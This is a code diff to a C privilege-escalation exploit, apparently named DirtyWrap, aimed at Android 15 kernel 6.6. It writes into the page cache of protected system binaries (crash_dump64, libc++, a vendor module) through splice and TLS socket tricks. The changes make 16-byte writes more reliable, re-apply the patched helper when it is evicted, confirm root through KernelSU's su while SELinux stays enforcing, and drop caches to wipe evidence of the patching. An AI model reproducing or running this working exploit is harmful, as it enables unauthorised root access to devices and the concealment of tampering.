@@ -1,0 +1,253 @@
+--- a/src/exp_dw.c
++++ b/src/exp_dw.c
+@@ -287,6 +287,9 @@
+ #define DW_RACE_CHUNK_MAX 15
+ #define DW_RACE_ATTEMPTS 500
+ 
++static int patch_helper(void);
++static int ensure_helper_patched(void);
++
+ static int patch_file_dw(const char *path, const char *payload, size_t len,
+                          size_t foff, int use_helper) {
+     int file_fd = -1;
+@@ -303,45 +306,100 @@
+     if (!check) goto done;
+     size_t pos = 0;
+     while (pos < len) {
++        if (use_helper && ensure_helper_patched() != 0) {
++            printf("patch_file_dw: crash_dump64 helper unavailable at 0x%zx\n", foff + pos);
++            goto done;
++        }
+         /* never straddle a page boundary */
+         size_t n = len - pos;
+         size_t pageleft = g_page_size - ((foff + pos) & (g_page_size - 1));
+         if (n > pageleft) n = pageleft;
++        if (use_helper) {
++            /* DirtyWrap via the crash_dump64 bridge only lands the first 16
++             * payload bytes of a larger skb in the target page on this
++             * kernel (6.6.118 android15-6.6). Writing in 16-byte records
++             * makes every record complete and verifiable. */
++            if (n > 16) n = 16;
++        }
+         int wrote = 0;
+         struct DwTransport t;
+         int pfd[2] = {-1, -1};
+         if (transport_open(&t) == 0) {
+             if (pipe(pfd) == 0) {
++                /* Never block forever if the crash_dump64 bridge exits without
++                 * writing (e.g. its page-cache patch was dropped): splice then
++                 * fails with EAGAIN and the normal error path runs. */
++                int fl = fcntl(pfd[0], F_GETFL, 0);
++                if (fl >= 0) fcntl(pfd[0], F_SETFL, fl | O_NONBLOCK);
+                 int ok = 0;
+-                if (use_helper) {
+-                    int st = spawn_crash_dump((off_t)(foff + pos), (int)n, pfd[1], NULL);
++                int st = -999;
++                int step_fail = 0;
++                int step_errno = 0;
++                ssize_t r_sp = -1, r_send = -1, r_z = -1;
++                if (use_helper) {
++                    st = spawn_crash_dump((off_t)(foff + pos), (int)n, pfd[1], NULL);
+                     ok = (st >= 0 && WIFEXITED(st) && WEXITSTATUS(st) == 0);
++                    if (!ok) step_fail = 1;
+                 } else {
+                     off_t off = (off_t)(foff + pos);
+                     ok = (splice(file_fd, &off, pfd[1], NULL, n, SPLICE_F_MOVE) == (ssize_t)n);
++                    if (!ok) step_fail = 1;
+                 }
+-                if (ok)
+-                    ok = (splice(pfd[0], NULL, t.tls, NULL, n, SPLICE_F_MORE) == (ssize_t)n);
+-                if (ok)
+-                    ok = (send(t.sp[0], "CCCCCCCCCCCCCCCC", 16, 0) == 16);
+-                if (ok)
+-                    ok = (splice(t.sp[1], NULL, pfd[1], NULL, 16, 0) == 16);
+-                if (ok)
+-                    ok = (splice(pfd[0], NULL, t.tls, NULL, 16, SPLICE_F_MORE) == 16);
+-                if (ok)
+-                    ok = (send(t.tls, payload + pos, n, MSG_MORE) == (ssize_t)n);
+-                (void)send(t.tls, "Z", 1, 0);
++                if (ok) {
++                    ssize_t r = splice(pfd[0], NULL, t.tls, NULL, n, SPLICE_F_MORE);
++                    if (r != (ssize_t)n) { ok = 0; step_fail = 2; step_errno = errno; }
++                }
++                if (ok) {
++                    r_sp = send(t.sp[0], "CCCCCCCCCCCCCCCC", 16, 0);
++                    if (r_sp != 16) { ok = 0; step_fail = 3; step_errno = errno; }
++                }
++                if (ok) {
++                    ssize_t r = splice(t.sp[1], NULL, pfd[1], NULL, 16, 0);
++                    if (r != 16) { ok = 0; step_fail = 4; step_errno = errno; }
++                }
++                if (ok) {
++                    ssize_t r = splice(pfd[0], NULL, t.tls, NULL, 16, SPLICE_F_MORE);
++                    if (r != 16) { ok = 0; step_fail = 5; step_errno = errno; }
++                }
++                if (ok) {
++                    r_send = send(t.tls, payload + pos, n, MSG_MORE);
++                    if (r_send != (ssize_t)n) { ok = 0; step_fail = 6; step_errno = errno; }
++                }
++                r_z = send(t.tls, "Z", 1, 0);
+                 uint8_t drain[4096];
+                 (void)recv(t.tls, drain, sizeof(drain), MSG_DONTWAIT);
+-                if (ok) {
+-                    int vr = use_helper
+-                        ? read_vendor_content((off_t)(foff + pos), check, (int)n)
+-                        : (pread(file_fd, check, n, (off_t)(foff + pos)) == (ssize_t)n ? 0 : -1);
+-                    if (vr == 0 && memcmp(check, payload + pos, n) == 0) {
+-                        pos += n;
+-                        wrote = 1;
++                int vr = -99;
++                size_t mis = n;
++                if (use_helper) {
++                    vr = read_vendor_content((off_t)(foff + pos), check, (int)n);
++                    if (vr == 0) {
++                        for (size_t k = 0; k < n; k++) {
++                            if (check[k] != (uint8_t)payload[pos + k]) { mis = k; break; }
++                        }
++                    }
++                    if (!(ok && vr == 0 && mis == n)) {
++                        printf("patch_file_dw: helper write mismatch at 0x%zx n=%zu (ok=%d step=%d errno=%d vr=%d mis=%zu)\n",
++                               foff + pos, n, ok, step_fail, step_errno, vr, mis);
++                        if (vr == 0) {
++                            printf("  got:");
++                            for (size_t k = 0; k < 32 && k < n; k++) printf(" %02x", check[k]);
++                            printf("\n  want:");
++                            for (size_t k = 0; k < 32 && k < n; k++) printf(" %02x", (uint8_t)payload[pos + k]);
++                            printf("\n");
++                        }
+                     }
+                 }
++                if (!use_helper && ok) {
++                    vr = (pread(file_fd, check, n, (off_t)(foff + pos)) == (ssize_t)n ? 0 : -1);
++                    if (vr != 0) mis = 0;
++                    else for (size_t k = 0; k < n; k++) {
++                        if (check[k] != (uint8_t)payload[pos + k]) { mis = k; break; }
++                    }
++                }
++                if (ok && vr == 0 && mis == n) {
++                    pos += n;
++                    wrote = 1;
++                }
+                 close(pfd[0]);
+                 close(pfd[1]);
+             }
+@@ -549,6 +607,55 @@
+     return 0;
+ }
+ 
++/* The crash_dump64 page-cache patch can be evicted mid-run by memory
++ * pressure (observed after the KernelSU late-load on 6.6.118). Re-apply it on
++ * demand so the vendor-carrier restore step never spawns an unpatched
++ * crash_dump64 and hangs on an empty pipe. */
++static int ensure_helper_patched(void) {
++    /* Both crash_dump64 and splicehelper are ELF images with identical magic,
++     * so compare the entire helper payload, not just its first bytes. */
++    unsigned char hdr[4096];
++    size_t want = (size_t)(splice_helper_end - splice_helper_start);
++    if (want > sizeof(hdr)) want = sizeof(hdr);
++    int fd = open(kCrashDump, O_RDONLY);
++    if (fd >= 0) {
++        ssize_t r = pread(fd, hdr, want, 0);
++        close(fd);
++        if (r == (ssize_t)want && memcmp(hdr, splice_helper_start, want) == 0)
++            return 0;
++    }
++    printf("[*] crash_dump64 bridge missing from page cache; re-applying\n");
++    return patch_helper();
++}
++
++/* Once KernelSU's late-load has installed /system/bin/su, the shell user can
++ * drop the page cache as root: every DirtyWrap-modified clean page then falls
++ * back to its on-disk bytes (vendor carrier, crash_dump64, libc++). */
++static int root_drop_caches(void) {
++    if (access("/system/bin/su", X_OK) != 0) {
++        printf("cleanup: /system/bin/su not visible in this namespace (%s)\n", strerror(errno));
++        return -1;
++    }
++    int rc = system("/system/bin/su -c 'sync; echo 3 > /proc/sys/vm/drop_caches'");
++    if (rc == 0) return 0;
++    printf("cleanup: su drop_caches failed (rc=%d)\n", rc);
++    return -1;
++}
++
++/* On this device the hook loads KernelSU through ksud late-load instead of
++ * leaving SELinux permissive: root is reachable through `su` (u:r:ksu:s0)
++ * while /sys/fs/selinux/enforce keeps reporting 1. Count that as success. */
++static int su_root_available(void) {
++    if (access("/system/bin/su", X_OK) != 0) return 0;
++    FILE *fp = popen("/system/bin/su -c id 2>/dev/null", "r");
++    if (!fp) return 0;
++    char buf[256] = {0};
++    int ok = 0;
++    if (fgets(buf, sizeof(buf), fp) && strstr(buf, "uid=0(")) ok = 1;
++    pclose(fp);
++    return ok;
++}
++
+ static int patch_ko(void) {
+     int andr = 0, major = 0, minor = 0;
+     if (read_device_versions(&andr, &major, &minor) != 0) {
+@@ -612,6 +719,7 @@
+ 
+ static int cleanup(void) {
+     int failed = 0;
++    int root_cleaned = 0;
+     int trampoline_safe = !g_libcxx_r.tramp_attempted;
+     int vendor_safe = !g_ko_attempted;
+     if (g_libcxx_r.valid) {
+@@ -634,9 +742,19 @@
+             else failed = 1;
+         }
+     }
++    /* If the hook chain granted root, evict the patched pages instead of
++     * walking the fragile bridge again. libc++ was already restored above. */
++    if (!failed && (g_ko_attempted || g_helper_attempted) && root_drop_caches() == 0) {
++        printf("[+] root available: page cache dropped (vendor carrier + crash_dump64 reverted to disk)\n");
++        stage_blob_remove("vendor.orig");
++        stage_blob_remove("vendor.target");
++        stage_blob_remove("crash_dump.orig");
++        vendor_safe = 1;
++        root_cleaned = 1;
++    }
+     /* The vendor carrier still needs the patched crash_dump bridge. Restore it
+      * before restoring crash_dump64 itself. */
+-    if (g_ko_attempted && g_ko_orig && libcxx_ko_target) {
++    if (!root_cleaned && g_ko_attempted && g_ko_orig && libcxx_ko_target) {
+         printf("restoring vendor carrier in %s\n", libcxx_ko_target);
+         if (patch_file_dw(libcxx_ko_target, (char *)g_ko_orig, g_ko_len, 0, 1) == 0) {
+             vendor_safe = 1;
+@@ -644,7 +762,7 @@
+             stage_blob_remove("vendor.target");
+         } else failed = 1;
+     }
+-    if (g_helper_attempted && g_helper_orig && vendor_safe) {
++    if (!root_cleaned && g_helper_attempted && g_helper_orig && vendor_safe) {
+         printf("restoring %s\n", kCrashDump);
+         if (patch_file_dw(kCrashDump, (char *)g_helper_orig, g_helper_len, 0, 0) == 0)
+             stage_blob_remove("crash_dump.orig");
+@@ -1047,8 +1165,12 @@
+                     printf("selinux enforce=%s (%s)\n", eb[0] == '0' ? "0" : "1",
+                            eb[0] == '0' ? "permissive" : "enforcing");
+                 if (en <= 0 || eb[0] != '0') {
+-                    printf("verify: SELinux is not permissive\n");
+-                    rc = 5;
++                    if (su_root_available()) {
++                        printf("verify: su grants uid=0 via KernelSU late-load (SELinux stays enforcing)\n");
++                    } else {
++                        printf("verify: SELinux is not permissive\n");
++                        rc = 5;
++                    }
+                 }
+             } else {
+                 printf("selinux enforce: cannot read (%s)\n", strerror(errno));
+--- a/src/dw_netd_root_full.c
++++ b/src/dw_netd_root_full.c
+@@ -829,7 +829,7 @@
+         fprintf(stderr, "[-] stage 1 returned %d\n", rc);
+         return 1;
+     }
+-    fprintf(stderr, "[+] stage 1 done. SELinux should be permissive now.\n");
++    fprintf(stderr, "[+] stage 1 done. Root shell available via su (SELinux state may vary).\n");
+     return 0;
+ }
+ 
